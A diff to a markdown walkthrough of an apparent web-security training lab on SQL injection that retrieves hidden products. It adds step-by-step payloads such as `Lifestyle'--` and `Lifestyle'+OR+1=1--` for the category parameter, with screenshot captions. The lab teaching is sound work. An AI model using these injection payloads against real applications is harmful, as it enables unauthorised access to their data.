@@ -118,18 +118,23 @@ To solve the lab, perform a SQL injection attack that causes the application to 
 
 ![Burp — intercept category request](images/lab-0.1-retrieving-hidden-data/intercept-01.png)
 
-![Repeater — single quote causes error](images/lab-0.1-retrieving-hidden-data/error-01.png)
+![Repeater — single quote `Lifestyle'` causes 500 error](images/lab-0.1-retrieving-hidden-data/01-error-single-quote.png)
 
-![Repeater — comment out rest with --+](images/lab-0.1-retrieving-hidden-data/comment-01.png)
+![Repeater — comment out rest with `Lifestyle'--` returns 200 OK](images/lab-0.1-retrieving-hidden-data/02-comment-out-rest.png)
 
-![Repeater — OR 1=1 returns all products](images/lab-0.1-retrieving-hidden-data/true-01.png)
+![Repeater — false condition `Lifestyle'+OR+1=0--` returns only Lifestyle products](images/lab-0.1-retrieving-hidden-data/03-or-1-0-false-condition.png)
+
+![Repeater — true condition `Lifestyle'+OR+1=1--` returns all products](images/lab-0.1-retrieving-hidden-data/04-or-1-1-all-products.png)
+
+![Lab solved — "Congratulations, you solved the lab!"](images/lab-0.1-retrieving-hidden-data/05-lab-solved.png)
 
 ##### Tutorial
 
-1. Intercept the category request and send it to **Repeater**.
-2. `category=Gifts'` → `500 Internal Server Error`.
-3. `category=Gifts'--` → `200 OK` (comments out the rest).
-4. `category=Gifts'+OR+1=1--` → returns unreleased products — **lab solved**.
+1. Open the lab and intercept the category request (`GET /filter?category=Lifestyle`), then send it to **Repeater**.
+2. `category=Lifestyle'` → `500 Internal Server Error` (the single quote breaks the SQL query).
+3. `category=Lifestyle'--` → `200 OK` (the `--` comments out the rest of the query, including `AND released = 1`).
+4. `category=Lifestyle'+OR+1=0--` → `200 OK` but only `Lifestyle` products are returned (`1=0` is false, so the `OR` adds nothing).
+5. `category=Lifestyle'+OR+1=1--` → `200 OK` and returns **all** products, including unreleased ones (`1=1` is always true) — **lab solved**.
 
 ##### Reference
 
